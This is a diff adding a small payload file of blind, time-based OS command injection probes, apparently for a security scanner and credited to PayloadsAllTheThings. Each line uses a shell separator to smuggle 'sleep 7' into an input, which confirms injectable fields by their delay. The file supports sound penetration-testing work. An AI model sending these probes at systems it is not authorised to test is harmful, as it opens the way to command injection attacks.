@@ -1,0 +1,10 @@
+# cmdi / time_based — time-delay confirmation payloads. Provenance:
+# PayloadsAllTheThings OS-Command-Injection § blind-time-based.
+; sleep 7
+`sleep 7`
+$(sleep 7)
+| sleep 7
+& sleep 7
+&& sleep 7
+|| sleep 7
+test || sleep 7
